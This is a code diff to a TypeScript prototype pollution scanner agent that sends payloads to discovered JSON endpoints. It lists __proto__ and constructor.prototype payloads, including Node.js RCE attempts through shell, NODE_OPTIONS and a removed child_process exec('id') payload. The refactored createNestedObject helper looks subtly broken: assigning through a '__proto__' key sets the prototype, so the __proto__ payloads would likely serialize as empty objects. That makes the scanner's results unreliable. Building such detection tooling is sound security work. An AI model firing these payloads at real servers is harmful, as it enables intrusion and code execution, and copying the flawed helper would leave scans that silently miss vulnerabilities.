@@ -42,24 +42,24 @@ export class PrototypePollutionAgent extends BaseAgent<PrototypePollutionJob> {
   // Prototype pollution payloads
   private readonly POLLUTION_PAYLOADS = [
     // __proto__ based
-    { key: '__proto__[polluted]', value: 'true' },
     { key: '__proto__.polluted', value: 'true' },
-    { key: 'constructor[prototype][polluted]', value: 'true' },
-    { key: 'constructor.prototype.polluted', value: 'true' },
+    { key: '__proto__.isAdmin', value: 'true' },
     
-    // Nested pollution
-    { key: '__proto__', value: { polluted: 'true' } },
-    { key: 'constructor', value: { prototype: { polluted: 'true' } } },
+    // constructor.prototype based
+    { key: 'constructor.prototype.polluted', value: 'true' },
+    { key: 'constructor.prototype.isAdmin', value: 'true' },
     
     // RCE payloads (Node.js)
     { key: '__proto__.shell', value: '/proc/self/exe' },
     { key: '__proto__.NODE_OPTIONS', value: '--require /etc/passwd' },
-    { key: '__proto__.env', value: { NODE_OPTIONS: '--require /etc/passwd' } },
   ];
 
   constructor() {
     super('prototype-pollution');
   }
+
+  public readonly name: string = 'Prototype Pollution Agent';
+  public readonly description: string = 'Detects JavaScript prototype pollution vulnerabilities.';
 
   protected getSteps() {
     return [
@@ -196,6 +196,18 @@ export class PrototypePollutionAgent extends BaseAgent<PrototypePollutionJob> {
     }
   }
 
+  private createNestedObject(key: string, value: any): any {
+    const result: any = {};
+    const parts = key.split('.');
+    let current = result;
+    for (let i = 0; i < parts.length - 1; i++) {
+        current[parts[i]] = {};
+        current = current[parts[i]];
+    }
+    current[parts[parts.length - 1]] = value;
+    return result;
+  }
+
   /**
    * Discover JSON endpoints
    */
@@ -239,33 +251,30 @@ export class PrototypePollutionAgent extends BaseAgent<PrototypePollutionJob> {
 
     for (const endpoint of endpoints) {
       // Test JSON body pollution
-      const payloads = [
-        { '__proto__': { 'polluted': 'yes' } },
-        { '__proto__': { 'isAdmin': true } },
-        { 'x': { '__proto__': { 'polluted': 'yes' } } },
-      ];
-
-      for (const payload of payloads) {
-        try {
-          const response = await this.makeRequest(endpoint, 'POST', JSON.stringify(payload), {
-            'Content-Type': 'application/json',
-          });
-
-          // Check for pollution indicators
-          if (this.checkPollutionIndicators(response)) {
-            findings.push({
-              vulnerability: 'Server-Side Prototype Pollution via __proto__',
-              variant: 'server-side',
-              severity: 'critical',
-              endpoint,
-              payload: JSON.stringify(payload),
-              description: 'The application is vulnerable to prototype pollution via __proto__ injection in JSON body.',
-              impact: 'Remote code execution, privilege escalation, denial of service',
-              evidence: response.body.substring(0, 500),
+      for (const payloadItem of this.POLLUTION_PAYLOADS) {
+        if (payloadItem.key.startsWith('__proto__.')) {
+          const payload = this.createNestedObject(payloadItem.key, payloadItem.value);
+          try {
+            const response = await this.makeRequest(endpoint, 'POST', JSON.stringify(payload), {
+              'Content-Type': 'application/json',
             });
-            break;
-          }
-        } catch {}
+
+            // Check for pollution indicators
+            if (this.checkPollutionIndicators(response)) {
+              findings.push({
+                vulnerability: 'Server-Side Prototype Pollution via __proto__',
+                variant: 'server-side',
+                severity: 'critical',
+                endpoint,
+                payload: JSON.stringify(payload),
+                description: 'The application is vulnerable to prototype pollution via __proto__ injection in JSON body.',
+                impact: 'Remote code execution, privilege escalation, denial of service',
+                evidence: response.body.substring(0, 500),
+              });
+              break;
+            }
+          } catch {}
+        }
       }
     }
 
@@ -279,31 +288,29 @@ export class PrototypePollutionAgent extends BaseAgent<PrototypePollutionJob> {
     const findings: PollutionFinding[] = [];
 
     for (const endpoint of endpoints) {
-      const payloads = [
-        { 'constructor': { 'prototype': { 'polluted': 'yes' } } },
-        { 'x': { 'constructor': { 'prototype': { 'polluted': 'yes' } } } },
-      ];
-
-      for (const payload of payloads) {
-        try {
-          const response = await this.makeRequest(endpoint, 'POST', JSON.stringify(payload), {
-            'Content-Type': 'application/json',
-          });
-
-          if (this.checkPollutionIndicators(response)) {
-            findings.push({
-              vulnerability: 'Server-Side Prototype Pollution via constructor.prototype',
-              variant: 'server-side',
-              severity: 'critical',
-              endpoint,
-              payload: JSON.stringify(payload),
-              description: 'The application is vulnerable to prototype pollution via constructor.prototype injection.',
-              impact: 'Remote code execution, privilege escalation, denial of service',
-              evidence: response.body.substring(0, 500),
+      for (const payloadItem of this.POLLUTION_PAYLOADS) {
+        if (payloadItem.key.startsWith('constructor.prototype.')) {
+          const payload = this.createNestedObject(payloadItem.key, payloadItem.value);
+          try {
+            const response = await this.makeRequest(endpoint, 'POST', JSON.stringify(payload), {
+              'Content-Type': 'application/json',
             });
-            break;
-          }
-        } catch {}
+
+            if (this.checkPollutionIndicators(response)) {
+              findings.push({
+                vulnerability: 'Server-Side Prototype Pollution via constructor.prototype',
+                variant: 'server-side',
+                severity: 'critical',
+                endpoint,
+                payload: JSON.stringify(payload),
+                description: 'The application is vulnerable to prototype pollution via constructor.prototype injection.',
+                impact: 'Remote code execution, privilege escalation, denial of service',
+                evidence: response.body.substring(0, 500),
+              });
+              break;
+            }
+          } catch {}
+        }
       }
     }
 
@@ -355,37 +362,34 @@ export class PrototypePollutionAgent extends BaseAgent<PrototypePollutionJob> {
     const findings: PollutionFinding[] = [];
 
     // RCE payloads for Node.js
-    const rcePayloads = [
-      { '__proto__': { 'shell': '/proc/self/exe' } },
-      { '__proto__': { 'argv0': 'node' } },
-      { '__proto__': { 'env': { 'AAAA': 'require("child_process").exec("id")' } } },
-    ];
-
     for (const endpoint of endpoints) {
-      for (const payload of rcePayloads) {
-        try {
-          const response = await this.makeRequest(endpoint, 'POST', JSON.stringify(payload), {
-            'Content-Type': 'application/json',
-          });
-
-          // Check for RCE indicators (error messages, command output)
-          if (response.body.includes('uid=') || 
-              response.body.includes('child_process') ||
-              response.body.includes('spawn') ||
-              response.status === 500) {
-            findings.push({
-              vulnerability: 'RCE via Prototype Pollution',
-              variant: 'server-side',
-              severity: 'critical',
-              endpoint,
-              payload: JSON.stringify(payload),
-              description: 'The application may be vulnerable to remote code execution via prototype pollution.',
-              impact: 'Complete server compromise',
-              evidence: response.body.substring(0, 500),
+      for (const payloadItem of this.POLLUTION_PAYLOADS) {
+        if (payloadItem.key.startsWith('__proto__.shell') || payloadItem.key.startsWith('__proto__.NODE_OPTIONS')) {
+          const payload = this.createNestedObject(payloadItem.key, payloadItem.value);
+          try {
+            const response = await this.makeRequest(endpoint, 'POST', JSON.stringify(payload), {
+              'Content-Type': 'application/json',
             });
-            break;
-          }
-        } catch {}
+
+            // Check for RCE indicators (error messages, command output)
+            if (response.body.includes('uid=') || 
+                response.body.includes('child_process') ||
+                response.body.includes('spawn') ||
+                response.status === 500) {
+              findings.push({
+                vulnerability: 'RCE via Prototype Pollution',
+                variant: 'server-side',
+                severity: 'critical',
+                endpoint,
+                payload: JSON.stringify(payload),
+                description: 'The application may be vulnerable to remote code execution via prototype pollution.',
+                impact: 'Complete server compromise',
+                evidence: response.body.substring(0, 500),
+              });
+              break;
+            }
+          } catch {}
+        }
       }
     }
 
